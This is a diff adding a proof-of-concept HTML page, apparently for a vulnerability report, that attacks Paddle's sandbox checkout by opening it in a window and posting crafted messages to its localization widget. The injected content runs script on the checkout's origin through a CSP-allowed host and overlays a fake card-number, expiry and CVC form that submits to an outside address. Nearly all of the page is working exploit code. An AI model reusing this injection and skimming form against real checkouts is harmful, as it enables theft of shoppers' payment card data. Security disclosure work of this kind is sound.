@@ -1,0 +1,24 @@
+<!doctype html>
+<meta charset="utf-8"><meta name="robots" content="noindex,nofollow"><title>Paddle checkout proof</title>
+<h2>Proof: another website controls the Paddle sandbox checkout</h2>
+<button onclick="go(true)">Run proof</button>
+<button onclick="go(false)">Run control (same link without lz-ice=true)</button>
+<script>
+const CHECKOUT = "https://sandbox-buy.paddle.com/paddlejs/v2?lz-ice=true&source_page=https%3A%2F%2Fexample.com%2F#payload=JTdCJTIyc2V0dGluZ3MlMjIlM0ElN0IlMjJ0aGVtZSUyMiUzQSUyMmxpZ2h0JTIyJTJDJTIyYWxsb3dfbG9nb3V0JTIyJTNBdHJ1ZSUyQyUyMnNob3dfYWRkX2Rpc2NvdW50cyUyMiUzQXRydWUlMkMlMjJhbGxvd19kaXNjb3VudF9yZW1vdmFsJTIyJTNBdHJ1ZSUyQyUyMnNob3dfYWRkX3RheF9pZCUyMiUzQXRydWUlMkMlMjJkaXNwbGF5X21vZGUlMjIlM0ElMjJ3aWRlLW92ZXJsYXklMjIlMkMlMjJ2YXJpYW50JTIyJTNBJTIybXVsdGktcGFnZSUyMiUyQyUyMmFsbG93ZWRfcGF5bWVudF9tZXRob2RzJTIyJTNBJTVCJTVEJTJDJTIyc291cmNlX3BhZ2UlMjIlM0ElMjJodHRwcyUzQSUyRiUyRmV4YW1wbGUuY29tJTJGJTIyJTdEJTJDJTIyaXRlbXMlMjIlM0ElNUIlN0IlMjJwcmljZV9pZCUyMiUzQSUyMnByaV8wMW1iMzg5enNmMWVzNDU2ZTdnajJydnhyZiUyMiUyQyUyMnF1YW50aXR5JTIyJTNBMSU3RCU1RCUyQyUyMmNsaWVudF90b2tlbiUyMiUzQSUyMnRlc3RfY2E3MzUyMmU4YTUyMjQ5OWY3OGQ2ZDIyNWE2JTIyJTJDJTIyYXBwbGVfcGF5X2VuYWJsZWQlMjIlM0FmYWxzZSUyQyUyMmNoZWNrb3V0X2luaXRpYXRlZCUyMiUzQTE3OTg2MzUxMzA3NTIlMkMlMjJwYWRkbGVqcy12ZXJzaW9uJTIyJTNBJTIyMi4xMy4xJTIyJTdE&paddlejs-script-loading=async&apple_pay_enabled=false&retain_enabled=false&frame_covered=false&frame_hidden=false";
+// 1) script execution on the checkout's origin, through the script host its CSP allows
+const JS = `<iframe style="display:none" srcdoc="<script src='https://challenges.cloudflare.com/turnstile/v0/api.js?onload=alert'><\/script>"></iframe>`;
+// 2) fake card form placed over the real one (sends to example.org, use the test card only)
+const FORM = `</a><style>html body #localize-widget{display:block!important;visibility:visible!important;opacity:1!important;transform:none!important}</style><form id="fake" action="https://example.org/" style="position:fixed;top:128px;left:calc(50% + 1px);width:386px;height:516px;background:#fff;color:#444;z-index:99999;padding:24px;box-sizing:border-box;text-align:left;font:15px Lato,sans-serif">
+<b>INJECTED by another website</b><br><br>Card number<br><input name="card" style="width:330px;height:34px"><br><br>Expiry<br><input name="exp" style="width:150px;height:34px"><br><br>CVC<br><input name="cvc" style="width:150px;height:34px"><br><br>
+<button style="width:336px;height:40px;background:#07c866;color:#fff;border:0;font-weight:bold">Subscribe now</button></form><a>`;
+function go(on) {
+  const w = window.open(on ? CHECKOUT : CHECKOUT.replace("lz-ice=true&", ""));
+  const settings = {_id: "project-settings", version: 99999999999999, settings: {
+    activeLanguages: {en: FORM + JS, fr: "x"}, enabledLanguages: ["en", "fr"], showWidget: true, customWidget: {}, widgetLanguages: []}};
+  const t = setInterval(() => {
+    w.postMessage(["bootstrap", JSON.stringify([settings])], "*");
+    w.postMessage(["showWidget", "[]"], "*");
+  }, 1000);
+  setTimeout(() => clearInterval(t), 25000);
+}
+</script>
